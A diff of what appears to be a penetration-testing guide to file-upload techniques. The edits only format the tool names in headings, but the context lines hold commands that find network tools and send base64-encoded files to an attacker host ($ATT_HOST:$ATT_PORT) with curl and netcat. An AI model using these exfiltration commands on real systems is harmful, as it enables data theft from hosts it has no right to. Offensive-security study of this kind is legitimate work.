@@ -15,7 +15,7 @@
 tools=("bash" "curl" "nc" "nc.traditional" "nmap" "openssl" "*telnet" "wget"); echo '[*] teminal - file upload - available options'; for tool in $tools; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done
 ```
 
-## bash (HTTP)
+## `bash` (HTTP)
 
 [https://www.gnu.org/software/bash/](https://www.gnu.org/software/bash/)
 
@@ -69,7 +69,7 @@ export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm
   </kbd>
 </p>
 
-## curl (HTTP; HTTPS)
+## `curl` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/curl](https://linux.die.net/man/1/curl)
 
@@ -183,7 +183,7 @@ export LFILE=testfile_200MB;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(curl -k https://$ATT_HOST:$ATT_PORT$ATT_PATH -F "file=@$LFILE"); echo "[*] REMOTE MD5 (SERVER): $(echo $res | sed -n 's/^.*(MD5 \(\S*\)).*$/\1/p')";
 ```
 
-## nc/nc.traditional (HTTP)
+## `nc`/`nc.traditional` (HTTP)
 
 [https://linux.die.net/man/1/nc](https://linux.die.net/man/1/nc)
 
@@ -215,13 +215,13 @@ cat $PWD/$LFILE | base64 -w0 > $PWD/${LFILE}.b64;
 
 **4. [CLIENT] upload base64-encoded file**
 
-(nc)
+(`nc`)
 
 ```
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; echo -e "PUT $ATT_PATH${LFILE}.b64 HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\nConnection: close\r\nContent-Length: $(stat -c '%s' ${LFILE}.b64)\r\n\r\n$(<${LFILE}.b64)" | nc $ATT_HOST $ATT_PORT; rm $PWD/${LFILE}.b64;
 ```
 
-(nc.traditional)
+(`nc.traditional`)
 
 ```
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; echo -e "PUT $ATT_PATH${LFILE}.b64 HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\nConnection: close\r\nContent-Length: $(stat -c '%s' ${LFILE}.b64)\r\n\r\n$(<${LFILE}.b64)" | nc.traditional $ATT_HOST $ATT_PORT; rm $PWD/${LFILE}.b64;
@@ -245,7 +245,7 @@ export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm
   </kbd>
 </p>
 
-## nmap (HTTP/HTTPS)
+## `nmap` (HTTP/HTTPS)
 
 [https://linux.die.net/man/1/nmap](https://linux.die.net/man/1/nmap)
 
@@ -309,7 +309,7 @@ echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; nmap -p $
 
 **NOTE**: works with self-signed X.509 certificates
 
-## openssl (HTTPS)
+## `openssl` (HTTPS)
 
 [https://linux.die.net/man/1/openssl](https://linux.die.net/man/1/openssl)
 
@@ -367,7 +367,7 @@ export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm
   </kbd>
 </p>
 
-## telnet (HTTP)
+## `telnet` (HTTP)
 
 [https://linux.die.net/man/1/telnet](https://linux.die.net/man/1/telnet)
 
@@ -423,7 +423,7 @@ export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm
   </kbd>
 </p>
 
-## wget (HTTP; HTTPS)
+## `wget` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/wget](https://linux.die.net/man/1/wget)
 
